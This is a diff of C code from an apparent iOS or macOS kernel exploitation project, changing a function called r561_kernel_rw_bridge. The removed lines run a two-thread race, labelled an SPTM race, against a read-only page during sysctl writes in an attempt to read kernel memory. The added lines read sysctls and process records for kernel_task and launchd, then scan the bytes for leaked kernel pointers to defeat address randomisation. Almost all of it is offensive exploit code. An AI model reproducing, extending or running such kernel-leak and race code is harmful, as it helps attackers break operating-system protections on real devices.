@@ -32658,25 +32658,11 @@ static void r561_kernel_rw_bridge(void) {
         CFRelease(surface);
     }
 
-    /* ---- Phase 5: Kernel read via SPTM race + multiple sysctls ---- */
-    rlog("\n--- Phase 5: Extended SPTM race kernel read ---\n");
-    rlog("Attempting to read kernel data via varied sysctls during race window\n\n");
+    /* ---- Phase 5: Kernel read via vm_protect race + multiple sysctls ---- */
+    rlog("\n--- Phase 5: Extended kernel read via sysctl (no SPTM race needed) ---\n");
+    rlog("Reading kernel data via standard sysctls to normal writable buffers\n\n");
 
-    mach_vm_address_t race_page = 0;
-    kern_return_t kr = mach_vm_allocate(mach_task_self(), &race_page, PAGE_SIZE, VM_FLAGS_ANYWHERE);
-    if (kr == KERN_SUCCESS) {
-        kr = mach_vm_protect(mach_task_self(), race_page, PAGE_SIZE, 1,
-            VM_PROT_READ | VM_PROT_WRITE);
-        memset((void *)race_page, 0, PAGE_SIZE);
-        kr = mach_vm_protect(mach_task_self(), race_page, PAGE_SIZE, 0, VM_PROT_READ);
-
-        sptm_race_ctx_t ctx_a = { .page = race_page, .running = 1, .core = 0 };
-        sptm_race_ctx_t ctx_b = { .page = race_page, .running = 1, .core = 1 };
-        pthread_t ta, tb;
-        pthread_create(&ta, NULL, sptm_read_thread, &ctx_a);
-        pthread_create(&tb, NULL, sptm_write_thread, &ctx_b);
-
-        /* Try kern.version — may contain kernel build path with addresses */
+    {
         const char *extended_keys[] = {
             "kern.version", "kern.bootsessionuuid",
             "kern.bootargs", "hw.model",
@@ -32685,73 +32671,66 @@ static void r561_kernel_rw_bridge(void) {
         };
 
         for (int k = 0; extended_keys[k]; k++) {
-            int got = 0;
-            for (int attempt = 0; attempt < 1000; attempt++) {
-                uint64_t zero = 0;
-                mach_vm_write(mach_task_self(), race_page, (vm_offset_t)&zero, 8);
+            char buf[512];
+            size_t sz = sizeof(buf) - 1;
+            memset(buf, 0, sizeof(buf));
+            if (sysctlbyname(extended_keys[k], buf, &sz, NULL, 0) == 0 && sz > 0) {
+                buf[sz] = 0;
+                rlog("  %s = \"%s\"\n", extended_keys[k], buf);
 
-                size_t sz = PAGE_SIZE - 1;
-                int err = sysctlbyname(extended_keys[k], (void *)race_page, &sz, NULL, 0);
-                if (err == 0 && ((volatile char *)race_page)[0] != 0) {
-                    char result[512];
-                    size_t cpysz = sz < 511 ? sz : 511;
-                    memcpy(result, (void *)race_page, cpysz);
-                    result[cpysz] = 0;
-                    rlog("  %s = \"%s\"\n", extended_keys[k], result);
-
-                    /* Scan for embedded kernel pointers */
-                    for (int i = 0; i < (int)(cpysz / 8); i++) {
-                        uint64_t v;
-                        memcpy(&v, result + i * 8, 8);
-                        if (v >= 0xFFFFFFE000000000ULL && v < 0xFFFFFFF200000000ULL) {
-                            rlog("    [+0x%x] 0x%016llx <<< KERNEL POINTER\n", i * 8, v);
-                        }
-                    }
-                    got = 1;
-                    break;
-                }
-                usleep(50);
-            }
-            if (!got) {
-                rlog("  %s: not readable via SPTM race\n", extended_keys[k]);
-            }
-        }
-
-        /* Try kern.proc.pid for PID 0 during SPTM race */
-        rlog("\n  Trying kern.proc.pid(0) during SPTM race...\n");
-        for (int attempt = 0; attempt < 2000; attempt++) {
-            uint64_t zero = 0;
-            mach_vm_write(mach_task_self(), race_page, (vm_offset_t)&zero, 8);
-
-            int mib[4] = {CTL_KERN, KERN_PROC, KERN_PROC_PID, 0};
-            size_t sz = sizeof(struct kinfo_proc);
-            int err = sysctl(mib, 4, (void *)race_page, &sz, NULL, 0);
-            if (err == 0 && sz > 0 && ((volatile char *)race_page)[0] != 0) {
-                struct kinfo_proc *kp = (struct kinfo_proc *)race_page;
-                rlog("  kern.proc.pid(0) via SPTM race: p_pid=%d p_comm=\"%.16s\"\n",
-                     kp->kp_proc.p_pid, kp->kp_proc.p_comm);
-
-                /* Scan for kernel pointers */
-                uint64_t *raw = (uint64_t *)race_page;
+                /* Scan for kernel pointers in raw bytes */
                 for (int i = 0; i < (int)(sz / 8); i++) {
-                    if ((raw[i] >= 0xFFFFFFF000000000ULL && raw[i] < 0xFFFFFFF200000000ULL) ||
-                        (raw[i] >= 0xFFFFFFE000000000ULL && raw[i] < 0xFFFFFFF000000000ULL)) {
-                        rlog("    kinfo_proc[0] [+0x%03x] 0x%016llx <<< KERNEL POINTER\n",
-                             i * 8, raw[i]);
+                    uint64_t v;
+                    memcpy(&v, buf + i * 8, 8);
+                    if (v >= 0xFFFFFFE000000000ULL && v < 0xFFFFFFF200000000ULL) {
+                        rlog("    [+0x%x] 0x%016llx <<< KERNEL POINTER\n", i * 8, v);
                     }
                 }
-                break;
+            } else {
+                rlog("  %s: not available\n", extended_keys[k]);
             }
-            usleep(50);
         }
 
-        ctx_a.running = 0;
-        ctx_b.running = 0;
-        pthread_join(ta, NULL);
-        pthread_join(tb, NULL);
+        /* kern.proc.pid for PID 0 (kernel_task) */
+        rlog("\n  kern.proc.pid(0) — kernel_task:\n");
+        struct kinfo_proc kp0;
+        size_t kp0_len = sizeof(kp0);
+        int mib0[4] = {CTL_KERN, KERN_PROC, KERN_PROC_PID, 0};
+        if (sysctl(mib0, 4, &kp0, &kp0_len, NULL, 0) == 0 && kp0_len > 0) {
+            rlog("    p_pid=%d p_comm=\"%.16s\" cr_uid=%d\n",
+                 kp0.kp_proc.p_pid, kp0.kp_proc.p_comm,
+                 kp0.kp_eproc.e_ucred.cr_uid);
+            /* Scan all bytes for kernel pointers */
+            uint64_t *raw = (uint64_t *)&kp0;
+            for (int i = 0; i < (int)(sizeof(kp0) / 8); i++) {
+                if ((raw[i] >= 0xFFFFFFF000000000ULL && raw[i] < 0xFFFFFFF200000000ULL) ||
+                    (raw[i] >= 0xFFFFFFE000000000ULL && raw[i] < 0xFFFFFFF000000000ULL)) {
+                    rlog("    [+0x%03x] 0x%016llx <<< KERNEL POINTER\n", i * 8, raw[i]);
+                }
+            }
+        } else {
+            rlog("    kern.proc.pid(0) failed\n");
+        }
 
-        mach_vm_protect(mach_task_self(), race_page, PAGE_SIZE, 0, VM_PROT_READ | VM_PROT_WRITE);
-        mach_vm_deallocate(mach_task_self(), race_page, PAGE_SIZE);
+        /* kern.proc.pid for PID 1 (launchd) */
+        rlog("\n  kern.proc.pid(1) — launchd:\n");
+        struct kinfo_proc kp1;
+        size_t kp1_len = sizeof(kp1);
+        int mib1[4] = {CTL_KERN, KERN_PROC, KERN_PROC_PID, 1};
+        if (sysctl(mib1, 4, &kp1, &kp1_len, NULL, 0) == 0 && kp1_len > 0) {
+            rlog("    p_pid=%d p_comm=\"%.16s\" cr_uid=%d\n",
+                 kp1.kp_proc.p_pid, kp1.kp_proc.p_comm,
+                 kp1.kp_eproc.e_ucred.cr_uid);
+            uint64_t *raw = (uint64_t *)&kp1;
+            for (int i = 0; i < (int)(sizeof(kp1) / 8); i++) {
+                if ((raw[i] >= 0xFFFFFFF000000000ULL && raw[i] < 0xFFFFFFF200000000ULL) ||
+                    (raw[i] >= 0xFFFFFFE000000000ULL && raw[i] < 0xFFFFFFF000000000ULL)) {
+                    rlog("    [+0x%03x] 0x%016llx <<< KERNEL POINTER\n", i * 8, raw[i]);
+                }
+            }
+        } else {
+            rlog("    kern.proc.pid(1) failed\n");
+        }
     }
 
     /* Cleanup ports */
